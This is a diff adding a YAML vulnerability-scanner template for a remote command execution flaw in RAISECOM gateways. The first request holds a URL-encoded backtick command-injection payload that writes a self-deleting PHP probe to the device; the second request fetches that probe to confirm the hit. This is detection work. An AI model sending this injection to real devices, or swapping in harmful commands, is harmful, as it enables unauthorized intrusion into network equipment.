@@ -1,0 +1,93 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-raisecom-listbaseconfig-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: GET
+      Url: /vpn/list_base_config.php?type=mod&parts=base_config&template=%60echo+-e+%27%3C%3Fphp+echo+%22ts7f3a9c2e8b1d4p6%22%3Bunlink(__FILE__)%3B%3F%3E%27%3E%2Fwww%2Ftmp%2Fts7f3a9c2e8b1d4p6.php%60
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: template 参数反引号注入命令，向 /www/tmp 写入只回显标记并自删除的 PHP 探针
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /tmp/ts7f3a9c2e8b1d4p6.php
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探针文件，验证标记回显（文件已被自删除逻辑清理）
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: RAISECOM
+Lang:
+    - php
+Tags:
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: RAISECOM 网关设备 list_base_config.php 远程命令执行（取回验证）
+        Description: |
+            RAISECOM 网关设备 /vpn/list_base_config.php 的 template 参数未过滤，值被拼入 shell
+            执行（反引号包裹），可向 /www/tmp 写入任意 PHP 文件。
+            判定依据（两步取回验证）：第 1 步写入只 echo 探测标记 ts7f3a9c2e8b1d4p6 并自删除的 PHP
+            探针，第 2 步 GET /tmp/ts7f3a9c2e8b1d4p6.php；只有 PHP 真的被解析执行、响应包含标记才命中，
+            误报率低。
+            已知边界：覆盖 web 根为 /www 的固件版本；探针执行一次即自删除。
+        Solution: |
+            升级 RAISECOM 固件；对 template 参数做白名单校验。
+        AffectedProducts: ""
+    en:
+        Name: RAISECOM Gateway list_base_config.php Remote Command Execution (Fetch-back Verify)
+        Description: |
+            The template parameter of /vpn/list_base_config.php on RAISECOM gateways is concatenated into
+            a shell command (backtick injection), allowing arbitrary PHP files to be written under
+            /www/tmp.
+            Detection (two-step fetch-back): step 1 writes a PHP probe that only echoes the marker
+            ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /tmp/ts7f3a9c2e8b1d4p6.php; a hit requires
+            the PHP to actually execute and echo the marker.
+            Known limits: covers firmware with /www as the webroot; the probe self-deletes after one run.
+        Solution: |
+            Upgrade RAISECOM firmware; whitelist the template parameter.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
